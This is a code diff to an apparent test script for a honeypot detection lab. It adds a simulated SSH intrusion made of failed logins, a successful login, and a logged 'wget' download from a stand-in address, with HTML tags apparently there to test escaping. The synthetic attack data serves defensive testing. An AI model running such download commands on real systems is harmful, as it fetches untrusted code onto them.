@@ -22,8 +22,17 @@ const actions = {
     const analysis = new AnalysisStore(app);
     while (await analysis.processOne());
   },
-  /** Another administrator's change. */
-  async settings() { const settings = new DetectionSettingsRepository(app), { revisionId } = await settings.current(); await settings.update(revisionId, { enabled: true, threshold: Number(first), windowSeconds: Number(second) }); },
+  /** An accepted login after three failed ones, and a download. */
+  async intrusion() {
+    const now = Date.now(), send = (n, event) => save(cowrie, { timestamp: new Date(now + n * 100).toISOString(), src_ip: first, protocol: 'ssh', session: 'intrusion', ...event });
+    for (let n = 0; n < 3; n++) await send(n, { eventid: 'cowrie.login.failed', username: 'visitor', password: 'synthetic-captured' });
+    await send(3, { eventid: 'cowrie.login.success', username: 'visitor', password: 'synthetic-captured' });
+    await send(4, { eventid: 'cowrie.command.input', input: 'wget http://192.0.2.1/<b>x</b>', message: 'CMD: wget http://192.0.2.1/<b>x</b>' });
+    const analysis = new AnalysisStore(app);
+    while (await analysis.processOne());
+  },
+  /** Another administrator's change of the first rule. */
+  async settings() { const settings = new DetectionSettingsRepository(app), [{ key, revisionId }] = await settings.current(); await settings.update(key, revisionId, { enabled: true, threshold: Number(first), windowSeconds: Number(second) }); },
   async claim() { if (!await new AssessmentRequestRepository(app).claim(labInstances.map(({ instanceId }) => instanceId), 600_000)) throw new Error('Nothing to claim'); },
   async finish() {
     const id = await running(), at = new Date().toISOString(), results = { 'health.honeypot-container': 'Passed', 'health.expected-services': 'Passed', 'network.isolation': 'Passed', 'configuration.resource-limits': 'Failed', 'pipeline.rabbitmq': 'Not Assessed' };
